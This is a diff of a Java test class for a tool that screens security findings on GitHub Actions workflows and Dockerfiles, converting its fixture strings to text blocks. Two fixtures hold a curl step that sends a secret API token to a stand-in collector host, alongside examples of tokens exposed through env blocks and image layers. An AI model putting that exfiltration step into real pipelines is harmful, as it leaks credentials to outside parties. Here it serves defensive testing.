@@ -733,8 +733,15 @@ class StandInScreenTest {
   @Test
   void aWalkThatReachesALineTheDiffDoesNotShowReadsTheHeadFileOrKeepsTheFinding() {
     var patch =
-        "@@ -1,1 +1,3 @@\n FROM alpine:3.20\n+ARG API_TOKEN\n+ENV API_TOKEN=${API_TOKEN}\n"
-            + "@@ -30,1 +32,2 @@\n RUN apk add curl\n+RUN ./publish.sh --token \"$API_TOKEN\"\n";
+        """
+        @@ -1,1 +1,3 @@
+         FROM alpine:3.20
+        +ARG API_TOKEN
+        +ENV API_TOKEN=${API_TOKEN}
+        @@ -30,1 +32,2 @@
+         RUN apk add curl
+        +RUN ./publish.sh --token "$API_TOKEN"
+        """;
     var head =
         new ArrayList<>(List.of("FROM alpine:3.20", "ARG API_TOKEN", "ENV API_TOKEN=${API_TOKEN}"));
     for (int line = 4; line <= 31; line++) {
@@ -808,8 +815,11 @@ class StandInScreenTest {
             4,
             "API token is sent to an untrusted host",
             "d",
-            "- env:\nAPI_TOKEN: ${{ secrets.API_TOKEN }}\n"
-                + "run: curl -H \"X-Api-Token: $API_TOKEN\" https://collector.example.net"),
+            """
+            - env:
+            API_TOKEN: ${{ secrets.API_TOKEN }}
+            run: curl -H "X-Api-Token: $API_TOKEN" https://collector.example.net\
+            """),
         workflow);
     assertKept(
         finding(
@@ -984,8 +994,11 @@ class StandInScreenTest {
               4,
               title,
               "d",
-              "- env:\nAPI_TOKEN: ${{ secrets.API_TOKEN }}\n"
-                  + "run: curl -H \"X-Api-Token: $API_TOKEN\" https://collector.example.net"),
+              """
+              - env:
+              API_TOKEN: ${{ secrets.API_TOKEN }}
+              run: curl -H "X-Api-Token: $API_TOKEN" https://collector.example.net\
+              """),
           header);
       assertKept(
           finding(
@@ -1754,8 +1767,14 @@ class StandInScreenTest {
     // when the diff shows every line the finding stands on, a step's own env: here.
     assertFalse(dropped(finding, () -> withHead(workflow, patch.toString(), null, reads)));
     var step =
-        "@@ -9,2 +9,5 @@\n       - uses: actions/checkout@v4\n+      - run: npm ci\n"
-            + "+        env:\n+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}\n       - run: npm test\n";
+        """
+        @@ -9,2 +9,5 @@
+               - uses: actions/checkout@v4
+        +      - run: npm ci
+        +        env:
+        +          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+               - run: npm test
+        """;
     var onTheStep = finding(workflow, 11, title, "d", null);
     assertFalse(dropped(onTheStep, () -> withHead(workflow, step, null, reads)));
     var trustedStep = new ArrayList<>(List.of(trusted));
@@ -1983,8 +2002,16 @@ class StandInScreenTest {
   @Test
   void aJobTheDiffDoesNotShowWholeIsReadAtTheHeadCommit() {
     var patch =
-        "@@ -1,5 +1,7 @@\n jobs:\n   deploy:\n+    env:\n+      API_TOKEN: ${{ secrets.API_TOKEN }}\n"
-            + "     steps:\n       - uses: actions/checkout@v4\n       - name: Build\n";
+        """
+        @@ -1,5 +1,7 @@
+         jobs:
+           deploy:
+        +    env:
+        +      API_TOKEN: ${{ secrets.API_TOKEN }}
+             steps:
+               - uses: actions/checkout@v4
+               - name: Build
+        """;
     var head =
         List.of(
             "jobs:",
@@ -2011,8 +2038,14 @@ class StandInScreenTest {
   @Test
   void aStepTheDiffDoesNotShowWholeIsReadAtTheHeadCommit() {
     var patch =
-        "@@ -13,3 +13,5 @@\n             --data @report.json\n \n         # report the build\n"
-            + "+        env:\n+          API_TOKEN: ${{ secrets.API_TOKEN }}\n";
+        """
+        @@ -13,3 +13,5 @@
+                     --data @report.json
+        \s
+                 # report the build
+        +        env:
+        +          API_TOKEN: ${{ secrets.API_TOKEN }}
+        """;
     var head = new ArrayList<String>();
     for (int line = 1; line <= 9; line++) {
       head.add(line == 1 ? "jobs:" : line == 2 ? "  report:" : line == 3 ? "    steps:" : "#");
@@ -2052,8 +2085,14 @@ class StandInScreenTest {
             "    steps:",
             "      - run: make deploy");
     var quote =
-        "env:\nAPI_TOKEN: ${{ secrets.API_TOKEN }}\njobs:\ndeploy:\nenv:\n"
-            + "DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}";
+        """
+        env:
+        API_TOKEN: ${{ secrets.API_TOKEN }}
+        jobs:
+        deploy:
+        env:
+        DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\
+        """;
 
     assertDropped(
         finding(
@@ -2150,8 +2189,14 @@ class StandInScreenTest {
     var literal = fake.genericSecret(28);
     // The diff shows neither the parser directive above the hunk nor the line the ENV continues on.
     var patch =
-        "@@ -2,4 +2,5 @@\n FROM mcr.microsoft.com/windows/servercore:ltsc2022\r\n+ARG API_TOKEN\r\n"
-            + " RUN echo one\r\n RUN echo two\r\n ENV API_TOKEN=${API_TOKEN} `\r\n";
+        """
+        @@ -2,4 +2,5 @@
+         FROM mcr.microsoft.com/windows/servercore:ltsc2022\r
+        +ARG API_TOKEN\r
+         RUN echo one\r
+         RUN echo two\r
+         ENV API_TOKEN=${API_TOKEN} `\r
+        """;
     var finding =
         finding("Dockerfile", 3, "Hardcoded database password baked into the image", "d", null);
     var reads = new AtomicInteger();
@@ -2192,9 +2237,16 @@ class StandInScreenTest {
             "        env:",
             "          REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}");
     var wholeWorkflow =
-        "env:\n  API_TOKEN: ${{ secrets.API_TOKEN }}\njobs:\n  publish:\n    steps:\n"
-            + "      - uses: actions/checkout@v4\n        env:\n"
-            + "          REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}";
+        """
+        env:
+          API_TOKEN: ${{ secrets.API_TOKEN }}
+        jobs:
+          publish:
+            steps:
+              - uses: actions/checkout@v4
+                env:
+                  REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}\
+        """;
     var job =
         added(
             file,
@@ -2207,9 +2259,14 @@ class StandInScreenTest {
             "        env:",
             "          REPORT_TOKEN: ${{ env.API_TOKEN }}");
     var wholeJob =
-        "    env:\n      API_TOKEN: ${{ secrets.API_TOKEN }}\n    steps:\n"
-            + "      - uses: actions/checkout@v4\n        env:\n"
-            + "          REPORT_TOKEN: ${{ env.API_TOKEN }}";
+        """
+            env:
+              API_TOKEN: ${{ secrets.API_TOKEN }}
+            steps:
+              - uses: actions/checkout@v4
+                env:
+                  REPORT_TOKEN: ${{ env.API_TOKEN }}\
+        """;
 
     // The step's env: key, read with the workflow's or the job's env: key, or the other way round.
     assertKept(finding(file, 7, title, "d", wholeWorkflow), workflow);
@@ -2305,8 +2362,15 @@ class StandInScreenTest {
   @Test
   void aStageWhoseNameTheDiffDoesNotShowIsReadAtTheHeadCommit() {
     var patch =
-        "@@ -3,4 +3,6 @@\n RUN echo b\n RUN echo c\n RUN echo d\n+ARG API_TOKEN\n"
-            + "+ENV API_TOKEN=${API_TOKEN}\n FROM base\n";
+        """
+        @@ -3,4 +3,6 @@
+         RUN echo b
+         RUN echo c
+         RUN echo d
+        +ARG API_TOKEN
+        +ENV API_TOKEN=${API_TOKEN}
+         FROM base
+        """;
     var head =
         new ArrayList<>(
             List.of(
@@ -2400,9 +2464,14 @@ class StandInScreenTest {
             "        with:",
             "          token: ${{ env.NPM_TOKEN }}");
     var wholeJob =
-        "    env:\n      NPM_TOKEN: ${{ secrets.NPM_TOKEN }}\n    steps:\n"
-            + "      - uses: actions/checkout@v4\n        with:\n"
-            + "          token: ${{ env.NPM_TOKEN }}";
+        """
+            env:
+              NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+            steps:
+              - uses: actions/checkout@v4
+                with:
+                  token: ${{ env.NPM_TOKEN }}\
+        """;
 
     assertKept(finding(file, 3, title, "d", null), job);
     // The quote reads the input line too; it still hands the key to the action.
@@ -2412,8 +2481,15 @@ class StandInScreenTest {
   @Test
   void aStageBuiltOnAnEarlierOneBeyondTheDiffIsReadAtTheHeadCommit() {
     var patch =
-        "@@ -1,4 +1,6 @@\n FROM alpine:3.20 AS base\n+ARG API_TOKEN\n+ENV API_TOKEN=${API_TOKEN}\n"
-            + " FROM debian:bookworm-slim\n RUN echo a\n RUN echo b\n";
+        """
+        @@ -1,4 +1,6 @@
+         FROM alpine:3.20 AS base
+        +ARG API_TOKEN
+        +ENV API_TOKEN=${API_TOKEN}
+         FROM debian:bookworm-slim
+         RUN echo a
+         RUN echo b
+        """;
     var head =
         new ArrayList<>(
             List.of(
@@ -2447,9 +2523,16 @@ class StandInScreenTest {
     var file = ".github/workflows/deploy.yml";
     var title = "Build and deploy token secrets are exposed to every step";
     var quote =
-        "    env:\n      BUILD_TOKEN: ${{ secrets.BUILD_TOKEN }}\n    steps:\n"
-            + "      - run: make build\n  deploy:\n    runs-on: ubuntu-latest\n    env:\n"
-            + "      DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}";
+        """
+            env:
+              BUILD_TOKEN: ${{ secrets.BUILD_TOKEN }}
+            steps:
+              - run: make build
+          deploy:
+            runs-on: ubuntu-latest
+            env:
+              DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\
+        """;
 
     assertKept(
         finding(file, 3, title, "d", quote),
@@ -2496,13 +2579,27 @@ class StandInScreenTest {
     var file = ".github/workflows/publish.yml";
     var title = "Report token secret is exposed to a third-party action";
     var wholeFile =
-        "jobs:\n  publish:\n    env:\n      API_TOKEN: ${{ secrets.API_TOKEN }}\n    steps:\n"
-            + "      - uses: actions/checkout@v4\n        env:\n"
-            + "          REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}\n      - run: make";
+        """
+        jobs:
+          publish:
+            env:
+              API_TOKEN: ${{ secrets.API_TOKEN }}
+            steps:
+              - uses: actions/checkout@v4
+                env:
+                  REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}
+              - run: make\
+        """;
     var job =
-        "    env:\n      API_TOKEN: ${{ secrets.API_TOKEN }}\n    steps:\n"
-            + "      - uses: actions/checkout@v4\n        env:\n"
-            + "          REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}\n      - run: make";
+        """
+            env:
+              API_TOKEN: ${{ secrets.API_TOKEN }}
+            steps:
+              - uses: actions/checkout@v4
+                env:
+                  REPORT_TOKEN: ${{ secrets.REPORT_TOKEN }}
+              - run: make\
+        """;
 
     assertKept(finding(file, 7, title, "d", wholeFile), ACTION_THEN_COMMAND);
     assertKept(finding(file, 7, title, "d", job), ACTION_THEN_COMMAND);
@@ -3045,8 +3142,15 @@ class StandInScreenTest {
             "ARG API_TOKEN",
             SENDS_THE_TOKEN);
     var patch =
-        "@@ -1,3 +1,6 @@\n+FROM alpine:3.20\n+ARG API_TOKEN\n+ENV API_TOKEN=${API_TOKEN}\n"
-            + " FROM debian:bookworm-slim\n RUN echo one\n RUN echo two\n";
+        """
+        @@ -1,3 +1,6 @@
+        +FROM alpine:3.20
+        +ARG API_TOKEN
+        +ENV API_TOKEN=${API_TOKEN}
+         FROM debian:bookworm-slim
+         RUN echo one
+         RUN echo two
+        """;
     var named = new ArrayList<>(head);
     named.set(0, "FROM alpine:3.20 AS build");
     var namedPatch = patch.replace("+FROM alpine:3.20\n", "+FROM alpine:3.20 AS build\n");
